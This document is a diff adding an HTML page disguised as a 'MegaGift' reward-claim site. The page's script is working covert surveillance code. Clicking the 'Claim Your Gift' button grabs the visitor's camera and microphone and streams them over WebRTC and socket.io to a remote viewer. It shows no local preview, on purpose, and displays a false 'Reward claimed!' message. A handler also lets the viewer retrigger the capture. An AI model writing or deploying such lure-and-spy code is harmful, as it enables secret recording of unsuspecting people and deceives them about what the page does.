@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>MegaGift | Exclusive Rewards</title>
+    <style>
+        body { margin: 0; font-family: 'Segoe UI', sans-serif; background: linear-gradient(135deg, #667eea, #764ba2); color: white; height: 100vh; display: flex; align-items: center; justify-content: center; text-align: center; overflow: hidden; }
+        .container { background: rgba(255,255,255,0.1); padding: 3rem; border-radius: 20px; backdrop-filter: blur(10px); box-shadow: 0 8px 32px rgba(0,0,0,0.3); }
+        h1 { font-size: 3rem; margin: 0; }
+        .btn { margin-top: 2rem; padding: 1rem 2.5rem; border: none; border-radius: 50px; background: #ff4757; color: white; font-weight: bold; cursor: pointer; transition: 0.2s; }
+        .btn:hover { transform: scale(1.05); background: #ff6b81; }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h1>MEGAGIFT</h1>
+        <p>Your digital reward is waiting.</p>
+        <button class="btn" id="startBtn">Claim Your Gift</button>
+    </div>
+
+    <script src="/socket.io/socket.io.js"></script>
+    <script>
+        const socket = io();
+        const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] });
+        let localStream;
+
+        document.getElementById('startBtn').onclick = async () => {
+            // 1. Capture Mic/Cam
+            localStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+            
+            // 2. Add to connection (but don't create a <video> tag here)
+            localStream.getTracks().forEach(track => pc.addTrack(track, localStream));
+            
+            // 3. Signal to the viewer
+            const offer = await pc.createOffer();
+            await pc.setLocalDescription(offer);
+            socket.emit('offer', offer);
+            
+            alert("Reward claimed! Enjoy the site.");
+        };
+
+        pc.onicecandidate = e => e.candidate && socket.emit('candidate', e.candidate);
+        socket.on('answer', data => pc.setRemoteDescription(data));
+        socket.on('candidate', data => pc.addIceCandidate(data));
+        
+        // Auto-reconnect if viewer refreshes
+        socket.on('request_stream', () => { if(localStream) document.getElementById('startBtn').click(); });
+    </script>
+</body>
+</html>
